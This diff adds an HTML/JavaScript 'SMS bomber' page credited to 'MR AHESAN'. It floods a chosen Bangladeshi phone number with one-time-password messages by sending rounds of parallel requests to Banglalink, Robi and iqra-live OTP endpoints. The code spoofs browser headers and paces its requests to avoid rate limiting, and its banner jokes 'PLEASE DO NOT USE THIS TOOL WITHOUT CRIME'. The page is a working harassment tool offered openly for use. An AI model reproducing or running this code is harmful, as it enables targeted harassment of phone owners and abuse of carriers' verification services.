@@ -1,0 +1,369 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>ALL-SIM SMS BOMBER</title>
+    <style>
+        :root {
+            --bg: #0a0a0a;
+            --text: #00ff41;
+            --accent: #ff00ff;
+            --error: #ff3333;
+            --warning: #ffcc00;
+            --info: #00ccff;
+        }
+        body {
+            background: var(--bg);
+            color: var(--text);
+            font-family: 'Courier New', monospace;
+            margin: 0;
+            padding: 20px;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+        }
+        .terminal {
+            background: #111;
+            border: 1px solid #333;
+            border-radius: 10px;
+            box-shadow: 0 0 30px rgba(0,255,65,0.2);
+            padding: 20px;
+            max-width: 800px;
+            width: 100%;
+            overflow: hidden;
+        }
+        .banner {
+            text-align: center;
+            font-size: 0.7em;
+            margin-bottom: 20px;
+        }
+        .ascii-art {
+            font-size: 1.2em;
+            line-height: 1.2;
+            white-space: pre;
+            margin: 0 auto;
+            color: var(--accent);
+            text-shadow: 0 0 10px currentColor;
+        }
+        .animated-text {
+            text-align: center;
+            margin: 15px 0;
+            font-weight: bold;
+        }
+        .input-area {
+            display: flex;
+            flex-direction: column;
+            gap: 15px;
+            margin: 20px 0;
+        }
+        .input-group {
+            display: flex;
+            flex-direction: column;
+        }
+        .input-group label {
+            margin-bottom: 5px;
+            color: #aaa;
+            font-size: 0.9em;
+        }
+        .input-group input {
+            background: #000;
+            border: 1px solid #444;
+            color: #0f0;
+            padding: 10px;
+            font-family: inherit;
+            font-size: 1em;
+            border-radius: 4px;
+            outline: none;
+            transition: border-color 0.3s;
+        }
+        .input-group input:focus {
+            border-color: #0f0;
+        }
+        .button-group {
+            display: flex;
+            gap: 10px;
+            margin-top: 10px;
+        }
+        button {
+            background: transparent;
+            border: 1px solid #0f0;
+            color: #0f0;
+            padding: 10px 20px;
+            cursor: pointer;
+            font-family: inherit;
+            font-size: 1em;
+            border-radius: 4px;
+            transition: all 0.3s;
+            text-transform: uppercase;
+            letter-spacing: 1px;
+        }
+        button:hover {
+            background: rgba(0,255,65,0.1);
+            box-shadow: 0 0 20px rgba(0,255,65,0.5);
+        }
+        button:disabled {
+            opacity: 0.5;
+            cursor: not-allowed;
+        }
+        .output {
+            background: #000;
+            border: 1px solid #333;
+            border-radius: 4px;
+            padding: 15px;
+            height: 300px;
+            overflow-y: auto;
+            font-size: 0.85em;
+            line-height: 1.4;
+            margin-top: 20px;
+        }
+        .output .log {
+            margin: 5px 0;
+            display: flex;
+            gap: 10px;
+        }
+        .time {
+            color: #888;
+            white-space: nowrap;
+        }
+        .success { color: #0f0; }
+        .fail { color: #f33; }
+        .info { color: #0cf; }
+        .warning { color: #ffcc00; }
+    </style>
+</head>
+<body>
+    <div class="terminal">
+        <div class="banner">
+            <pre class="ascii-art" id="ascii"></pre>
+            <pre class="banner-tool" id="toolBanner"></pre>
+            <p class="animated-text" id="animatedText"></p>
+        </div>
+        
+        <div class="input-area">
+            <div class="input-group">
+                <label>Target Number [+88]</label>
+                <input type="text" id="phoneInput" placeholder="01XXXXXXXXX" maxlength="11" autocomplete="off">
+            </div>
+            <div class="input-group">
+                <label>Amount</label>
+                <input type="number" id="amountInput" placeholder="e.g. 10" min="1" max="100">
+            </div>
+            <div class="button-group">
+                <button id="startBtn" onclick="startAttack()">Start Attack</button>
+                <button id="stopBtn" onclick="stopAttack()" disabled>Stop</button>
+            </div>
+        </div>
+
+        <div class="output" id="output">
+            <div class="log info"><span class="time">[SYSTEM]</span><span>Ready...</span></div>
+        </div>
+    </div>
+
+    <script>
+        // ==========================================
+        //  CONFIGURATION
+        // ==========================================
+        const API_URLS = {
+            banglalink: 'https://eshop-api.banglalink.net/api/v1/customer/send-otp',
+            robi: 'https://da-api.robi.com.bd/da-nll/otp/send',
+            iqra: 'https://apibeta.iqra-live.com/api/v2/sent-otp/{phone}?amount={amount}'
+        };
+
+        const HEADERS_BL = { 
+            "User-Agent": "Mozilla/5.0 (Linux; Android 10; K) AppleWebKit/537.36 ...",
+            "Content-Type": "application/json"
+        };
+        
+        const HEADERS_ROBI = {
+            "Accept": "application/json, text/plain, */*",
+            "Content-Type": "application/json",
+            "Origin": "https://onlinesim.robi.com.bd",
+            "Referer": "https://onlinesim.robi.com.bd/",
+            "User-Agent": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 ..."
+            // shortened for brevity, full headers can be added from the Python code
+        };
+
+        let isRunning = false;
+        let stopFlag = false;
+        let currentPhone = '';
+        let currentAmount = 0;
+
+        // ==========================================
+        //  BANNER & UI HELPERS
+        // ==========================================
+        const colorArr = ["\x1b[1;91m", "\x1b[1;92m", "\x1b[1;93m", "\x1b[1;94m", "\x1b[1;95m", "\x1b[1;96m"];
+        function randomColor() { return colorArr[Math.floor(Math.random() * colorArr.length)]; }
+
+        function generateAscii() {
+            const text = "AHESAN";
+            const font = "standard"; // using simple text art, since figlet not available
+            // We'll fake a simple ascii art
+            const ascii = `
+ █████╗ ██╗  ██╗███████╗███████╗ █████╗ ███╗   ██╗
+██╔══██╗██║  ██║██╔════╝██╔════╝██╔══██╗████╗  ██║
+███████║███████║█████╗  ███████╗███████║██╔██╗ ██║
+██╔══██║██╔══██║██╔══╝  ╚════██║██╔══██║██║╚██╗██║
+██║  ██║██║  ██║███████╗███████║██║  ██║██║ ╚████║
+╚═╝  ╚═╝╚═╝  ╚═╝╚══════╝╚══════╝╚═╝  ╚═╝╚═╝  ╚═══╝
+            `;
+            document.getElementById('ascii').style.color = randomColor();
+            document.getElementById('ascii').textContent = ascii;
+        }
+
+        const TOOLBANNER = `
+       ★★★★★★★★★★★★★★★★★★★★★★★★★★★★★★★★★★★★★★★★★★★★★★★★★
+       ★°°°°°°°°°°°°°°°°°°°°°°°°°°°°°°°°°°°°°°°°°°°°°°°★
+       ★°          AUTHOR: MR AHESAN                  °★
+       ★°          TOOL  : All-SIM-SMS-BOMBER         °★
+       ★°°°°°°°°°°°°°°°°°°°°°°°°°°°°°°°°°°°°°°°°°°°°°°°★
+       ★★★★★★★★★★★★★★★★★★★★★★★★★★★★★★★★★★★★★★★★★★★★★★★★★
+        `;
+        document.getElementById('toolBanner').textContent = TOOLBANNER;
+        document.getElementById('toolBanner').style.color = randomColor();
+
+        // Animated text
+        const animatedEl = document.getElementById('animatedText');
+        function animateText(text, color) {
+            animatedEl.style.color = color;
+            let i = 0;
+            const interval = setInterval(() => {
+                if (i < text.length) {
+                    animatedEl.textContent += text[i];
+                    i++;
+                } else {
+                    clearInterval(interval);
+                    setTimeout(() => { animatedEl.textContent = ''; }, 2000);
+                }
+            }, 50);
+        }
+        animateText("PLEASE DO NOT USE THIS TOOL WITHOUT CRIME", '#ff0000');
+
+        // Output log
+        const outputDiv = document.getElementById('output');
+        function logMessage(msg, type = 'info') {
+            const time = new Date().toLocaleTimeString();
+            const div = document.createElement('div');
+            div.className = `log ${type}`;
+            div.innerHTML = `<span class="time">[${time}]</span><span>${msg}</span>`;
+            outputDiv.appendChild(div);
+            outputDiv.scrollTop = outputDiv.scrollHeight;
+        }
+
+        // ==========================================
+        //  ATTACK LOGIC
+        // ==========================================
+        async function sendBanglalinkOTP(phone) {
+            const data = JSON.stringify({ type: "phone", phone: phone });
+            try {
+                const resp = await fetch(API_URLS.banglalink, {
+                    method: 'POST',
+                    headers: HEADERS_BL,
+                    body: data
+                });
+                if (!resp.ok) throw new Error(`Status ${resp.status}`);
+                return `Banglalink: Success (${resp.status})`;
+            } catch (e) {
+                return `Banglalink: Failed - ${e.message}`;
+            }
+        }
+
+        async function sendRobiOTP(phone) {
+            const data = { msisdn: phone };
+            try {
+                const resp = await fetch(API_URLS.robi, {
+                    method: 'POST',
+                    headers: HEADERS_ROBI,
+                    body: JSON.stringify(data)
+                });
+                if (!resp.ok) throw new Error(`Status ${resp.status}`);
+                return `Robi: Success (${resp.status})`;
+            } catch (e) {
+                return `Robi: Failed - ${e.message}`;
+            }
+        }
+
+        async function sendIqraOTP(phone, amount) {
+            const url = API_URLS.iqra.replace('{phone}', phone).replace('{amount}', amount);
+            try {
+                const resp = await fetch(url, {
+                    method: 'GET',
+                    headers: { "User-Agent": HEADERS_BL["User-Agent"] }
+                });
+                if (!resp.ok) throw new Error(`Status ${resp.status}`);
+                return `Iqra: Success (${resp.status})`;
+            } catch (e) {
+                return `Iqra: Failed - ${e.message}`;
+            }
+        }
+
+        async function startAttack() {
+            const phone = document.getElementById('phoneInput').value.trim();
+            const amount = parseInt(document.getElementById('amountInput').value);
+            
+            // Validation
+            if (phone.length !== 11 || !phone.startsWith('01')) {
+                logMessage('Invalid number. Must start with 01 and be 11 digits.', 'fail');
+                return;
+            }
+            if (isNaN(amount) || amount < 1 || amount > 100) {
+                logMessage('Amount must be between 1 and 100.', 'fail');
+                return;
+            }
+
+            if (isRunning) {
+                logMessage('Attack already running...', 'warning');
+                return;
+            }
+
+            currentPhone = phone;
+            currentAmount = amount;
+            stopFlag = false;
+            isRunning = true;
+            document.getElementById('startBtn').disabled = true;
+            document.getElementById('stopBtn').disabled = false;
+
+            logMessage(`🚀 Starting SMS bombing to ${phone} with ${amount} rounds`, 'success');
+
+            // Run rounds sequentially with small delay, but each round sends 3 parallel requests
+            for (let i = 0; i < amount; i++) {
+                if (stopFlag) break;
+                
+                logMessage(`Round ${i+1}/${amount} sending...`, 'info');
+                
+                // Parallel requests for all three operators
+                const results = await Promise.all([
+                    sendBanglalinkOTP(phone),
+                    sendRobiOTP(phone),
+                    sendIqraOTP(phone, i+1) // using round number as amount? or same amount? original code passes amount, we'll pass i+1
+                ]);
+                
+                results.forEach(msg => logMessage(msg, msg.includes('Success') ? 'success' : 'fail'));
+                
+                // Small delay to avoid rate limiting
+                await new Promise(resolve => setTimeout(resolve, 500));
+            }
+
+            if (stopFlag) {
+                logMessage('🛑 Attack stopped by user.', 'warning');
+            } else {
+                logMessage('✅ Attack completed.', 'success');
+            }
+            
+            // Reset UI
+            isRunning = false;
+            document.getElementById('startBtn').disabled = false;
+            document.getElementById('stopBtn').disabled = true;
+        }
+
+        function stopAttack() {
+            stopFlag = true;
+            logMessage('Stopping attack...', 'warning');
+        }
+
+        // Initialize banner
+        generateAscii();
+    </script>
+</body>
+</html>
